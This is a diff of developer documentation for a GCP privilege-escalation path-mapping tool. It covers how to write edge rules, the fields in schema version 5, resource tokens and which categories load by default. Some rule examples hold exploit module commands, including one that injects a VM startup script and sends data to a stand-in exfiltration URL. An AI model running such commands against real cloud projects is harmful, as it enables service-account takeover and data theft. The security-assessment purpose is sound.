@@ -23,7 +23,7 @@ If a required permission is missing from `og_permission_to_roles_map.json`, the 
 
 ## Rule File Format
 
-`og_defined_edges.json` has a `_schema` key (documentation only) plus category keys. **Each category uses a three-level structure: `category → subcategory → rule_name`.** The subcategory groups rules by the GCP service they target (e.g. `iam`, `compute`, `gke`).
+`og_defined_edges.json` is schema version 5 (`_schema.version` is `"5"`; v5 added the `default_include` and `sa_token_theft_without_actas` rule fields). It has a `_schema` key (documentation only) plus category keys. **Each category uses a three-level structure: `category → subcategory → rule_name`.** The subcategory groups rules by the GCP service they target (e.g. `iam`, `compute`, `gke`).
 
 ```json
 {
@@ -42,9 +42,9 @@ If a required permission is missing from `og_permission_to_roles_map.json`, the 
 }
 ```
 
-> **Important:** rules must be added under a subcategory object inside the category — not directly under the category key. A rule placed directly under `priv_escalation` (without a subcategory) will be silently ignored by the pipeline.
+> **Convention:** add rules under a subcategory object grouped by target service (`iam`, `compute`, `gke`, …), matching how the existing file is organized. The loader also accepts a rule placed directly under the category key (flat layout) — it flattens both layouts transparently — but the service-grouped form keeps the file readable, so prefer it.
 
-Add your rules under `priv_escalation` (SA identity assumption, IAM modification, code-execution paths) or `sensitive_resource_access` (data-read paths such as secrets). The pipeline loads both `priv_escalation` and `sensitive_resource_access` by default; use `--edge-categories priv_escalation,sensitive_resource_access,storage_read_access` or `--edge-categories all` to include `storage_read_access` too.
+Add your rules under `priv_escalation` (SA identity assumption, IAM modification, code-execution paths) or `sensitive_resource_access` (data-read paths such as secrets). By default the pipeline loads **only** `priv_escalation` rules, plus the single `CAN_READ_SECRET_DATA` rule from `sensitive_resource_access` (it is flagged `default_include`). Everything else in `sensitive_resource_access` and all of `storage_read_access` is opt-in: pass `--edge-categories priv_escalation,sensitive_resource_access,storage_read_access` (or `--edge-categories all`) to include them.
 
 There are two rule shapes: **single-permission** and **combo**.
 
@@ -75,6 +75,10 @@ A single-permission rule fires when one permission is found on a binding in scop
 | `description` | Recommended | Human-readable edge description |
 | `example_command` | Recommended | Example exploit command (shown in edge properties) |
 | `include_all_only` | Optional | `true` = only emit this edge when `--include-all` is passed |
+| `status` | Optional | Validation marker shown in edge properties: `VALIDATED`, `CONFIRMED`, or `PROPOSED` |
+| `require_node_sa` | Optional | `true` = only fire when the target node has an attached/associated service account (used by GKE node-SA rules) |
+| `default_include` | Optional | `true` loads this rule in the DEFAULT edge set even when its category isn't selected. Only `CAN_READ_SECRET_DATA` uses it today. |
+| `sa_token_theft_without_actas` | Optional (setIamPolicy rules) | `true`/`false`/`"partial"`. `false` or `"partial"` marks a resource-only setIamPolicy edge that is hidden by default and shown only with `--include-resource-iam`. |
 
 **Example:**
 
@@ -101,35 +105,37 @@ A combo rule fires when a principal holds **two** things simultaneously: a trigg
 | `edge` | Yes | The final edge type emitted (matches the rule's key name) |
 | `via` | Yes | `"capability"` — no existing resource required (e.g. create a new Cloud Run service); `"resource"` — matching resource must already exist (e.g. reset a running VM) |
 | `act_as` | Yes | The actAs check: always `{"permissions": ["iam.serviceAccounts.actAs"], "on": "service-account"}` |
-| `capability_resource_type` | Required when `via=capability` | Intermediate capability node type (e.g. `cloudrunservice`) |
+| `capability_resource_type` | Optional (used with `via=capability`) | Intermediate capability node type (e.g. `cloudrunservice`) |
+| `requires_resource_exists` | Optional | `true` = require a matching resource of the triggering type to already exist (used by `UPDATE_*_AS_SA` rules that modify an existing resource) |
+| `status` | Optional | Validation marker shown in edge properties: `VALIDATED`, `CONFIRMED`, or `PROPOSED` |
 | `description` | Recommended | Human-readable description |
 | `example_command` | Recommended | Example exploit command |
 
-**Capability example** (`via: "capability"` — no existing resource needed):
+**Capability example** (`via: "capability"` — no existing resource needed). This is an **illustrative** rule (not the shipping Cloud Run rule) that demonstrates the optional `capability_resource_type` field:
 
 ```json
-"CREATE_CLOUDRUN_SERVICE_AS_SA": {
+"CREATE_MYSERVICE_AS_SA": {
   "requires": [
     {
-      "permissions": ["run.services.create"],
-      "on": "cloudrunservice"
+      "permissions": ["myservice.instances.create"],
+      "on": "myserviceinstance"
     }
   ],
-  "edge": "CREATE_CLOUDRUN_SERVICE_AS_SA",
+  "edge": "CREATE_MYSERVICE_AS_SA",
   "via": "capability",
   "act_as": {
     "permissions": ["iam.serviceAccounts.actAs"],
     "on": "service-account"
   },
-  "description": "Deploy a Cloud Run service bound to the target SA and invoke it to execute arbitrary code.",
-  "example_command": "modules exploit_cloudrun_service_as_sa --project-id {project_id} --target-sa {target_sa} --exfil-mode logs --invoke --cleanup",
-  "capability_resource_type": "cloudrunservice"
+  "description": "Create a MyService instance bound to the target SA and invoke it to execute code as that SA.",
+  "example_command": "modules run exploit_myservice_as_sa --project-id {project_id} --target-sa {target_sa} --invoke --cleanup",
+  "capability_resource_type": "myserviceinstance"
 }
 ```
 
 Path shape:
 ```
-user → HAS_COMBO_BINDING → GCPIamMultiBinding → CREATE_CLOUDRUN_SERVICE_AS_SA → GCPIamCapability:cloudrunservice@project:X → CREATE_CLOUDRUN_SERVICE_AS_SA → service-account:target@project.iam.gserviceaccount.com
+user → HAS_COMBO_BINDING → GCPIamMultiBinding → CREATE_MYSERVICE_AS_SA → GCPIamCapability:myserviceinstance@project:X → CREATE_MYSERVICE_AS_SA → service-account:target@project.iam.gserviceaccount.com
 ```
 
 **Resource example** (`via: "resource"` — matching resource must already exist):
@@ -150,7 +156,7 @@ user → HAS_COMBO_BINDING → GCPIamMultiBinding → CREATE_CLOUDRUN_SERVICE_AS
     "on": "service-account"
   },
   "description": "Inject a startup script into a RUNNING VM's metadata, then reset it — executes code as the attached SA.",
-  "example_command": "modules exploit_compute_instance_as_sa --project-id {project_id} --instance-name {target_resource} --exfil-url https://BURP_COLLAB --mode startup-script"
+  "example_command": "modules run exploit_compute_instance_as_sa --project-id {project_id} --instance-name {target_resource} --exfil-url https://EXFIL_URL --mode startup-script"
 }
 ```
 
@@ -174,18 +180,30 @@ Use these in `on` (single-permission rules and `requires` entries):
 | `service-account` | IAM service account |
 | `secrets` | Secret Manager secret |
 | `kmskeyring` | KMS key ring |
-| `kmscryptokey` | KMS crypto key |
+| `kmscryptokey` | KMS crypto key (canonical; `kmskey` is an accepted alias that normalizes to this) |
 | `cloudrunservice` | Cloud Run service |
 | `cloudrunjob` | Cloud Run job |
+| `cloudrunworkerpool` | Cloud Run worker pool |
+| `cloudschedulerjob` | Cloud Scheduler job |
+| `cloudtasksqueue` | Cloud Tasks queue |
+| `composerenv` | Cloud Composer environment |
+| `cloudbuildbuild` | Cloud Build build |
 | `artifactregistryrepo` | Artifact Registry repository |
+| `k8scluster` | GKE cluster |
+| `fleetmembership` | GKE Fleet membership |
+| `workstation` | Cloud Workstation |
+| `apikey` | API key |
+| `gitrepolink` | Developer Connect / Git repository link |
+| `bigqueryconnection` | BigQuery connection |
+| `bigquerydataset` | BigQuery dataset |
+| `bigquerytable` | BigQuery table |
 | `pubsubtopic` | Pub/Sub topic |
 | `pubsubsubscription` | Pub/Sub subscription |
 | `cloudsqlinstance` | Cloud SQL instance |
-| `bigquerydataset` | BigQuery dataset |
-| `bigquerytable` | BigQuery table |
 | `spannerinstance` | Cloud Spanner instance |
 | `spannerdatabase` | Cloud Spanner database |
-| `cloudtasksqueue` | Cloud Tasks queue |
+
+This is a representative list; the authoritative set of tokens is the keys of `RESOURCE_TOKEN_TO_NODE_TYPE` in `gcpwn/modules/opengraph/utilities/helpers/graph/normalization.py`.
 
 ## Validation Workflow
 
@@ -201,3 +219,5 @@ modules run process_og_gcpwn_data --expand-inherited --reset --out Bloodhound_Ou
    - Edge kind exists and has the right name.
    - Path shape matches the intended rule pattern.
    - Scope and status filters work as expected (test with a known binding).
+
+> **Note:** a rule you add under `sensitive_resource_access` (other than `CAN_READ_SECRET_DATA`) or under `storage_read_access` will **not** appear in the default build — only `priv_escalation` loads by default. Rerun with `--edge-categories <category>` (or `--edge-categories all`) to include it, otherwise your new edge will look like it never fired.
